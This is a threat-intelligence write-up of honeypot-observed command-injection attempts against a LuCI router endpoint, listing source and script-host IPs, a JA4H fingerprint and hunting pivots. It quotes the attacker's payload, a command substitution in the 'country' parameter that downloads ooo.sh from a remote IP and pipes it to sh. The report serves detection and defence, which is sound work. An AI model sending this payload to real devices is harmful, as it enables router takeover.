@@ -1,0 +1,75 @@
+2026-12-30 (Wednesday): OOO.SH LuCI Command-Injection Activity
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- Source: Self-Generated Honeypot Activity
+
+NOTES:
+
+- Three HTTP GET requests were observed from one source IP between 2026-09-05 11:16:18 UTC and 2026-09-06 07:22:00 UTC.
+- All three requests used the same URI, user agent, and JA4H fingerprint.
+- The requests target a LuCI locale/country handling endpoint and place shell command substitution in the country parameter.
+- The embedded command retrieves and executes a shell script named ooo.sh from a separate IP address.
+
+DETAILS:
+
+Initial Access / Exploitation:
+
+- Three GET requests target `/cgi-bin/luci/;stok=/locale` with `form=country` and `operation=write`.
+- The `country` parameter contains shell command substitution:
+  `$(id>`wget hxxp://162.249.125[.]145/ooo.sh -O- | sh`)`
+- The command attempts to run `id`, then pipes the response from `ooo.sh` directly into `sh`.
+- The use of `wget -O-` indicates that the script is intended to be streamed to the shell rather than saved as a local file.
+
+INFRASTRUCTURE MAP:
+
+   Source: 89.42.231[.]200 (Netherlands; AS206264)
+      |
+      | GET requests to LuCI locale/country endpoint
+      | Payload includes command substitution
+      v
+   Script host: 162.249.125[.]145 (Romania; AS25198)
+      |
+      | hxxp://162.249.125[.]145/ooo.sh
+      v
+   Intended shell execution via pipe to sh
+
+INDICATORS:
+
+Source IP:
+- 89.42.231[.]200 - observed HTTP source; IPinfo reports the Netherlands, AS206264 Amarutu Technology Ltd.
+
+Script host:
+- 162.249.125[.]145 - referenced in the injected command as the ooo.sh download host; IPinfo reports Romania, AS25198 ZetServers.
+
+URI:
+
+- `/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id>`wget+hxxp://162.249.125[.]145/ooo.sh+-O-+|+sh`)` 
+- observed request path and query, with the URL scheme defanged.
+
+JA4+ FINGERPRINTS:
+
+- JA4H: `ge11nn020000_818f42cc3fd7_000000000000_000000000000` - present on all three observed requests.
+
+PIVOTS:
+
+- `89.42.231.200` - source of all three requests; pivot for related inbound activity.
+- `162.249.125.145` - referenced script host; pivot for outbound retrieval indicators and other references to `/ooo.sh`.
+- `ooo.sh` - script filename used in the command; hunt for this filename in web, proxy, DNS, and endpoint telemetry.
+- `ge11nn020000_818f42cc3fd7_000000000000_000000000000` - repeated JA4H fingerprint;
+- `/cgi-bin/luci/;stok=/locale` - targeted endpoint path.
+
+ASSESSMENT:
+
+- The requests contain an attempted command-injection payload targeting a LuCI endpoint, with a remote shell script streamed directly into `sh` (assessed from the command syntax).
+- The activity is consistent with an attempt to exploit an exposed or vulnerable Linux-based router-management interface. The supplied evidence does not identify the device model or establish successful exploitation.
+- No malware-family attribution is made. The filename `ooo.sh` is generic, and the script contents were not available.
+
+LIMITATIONS:
+
+- The available evidence contains three HTTP request records only. No response body, downloaded script, process telemetry, or post-exploitation activity is available.
+- Only IPinfo enrichment was used.
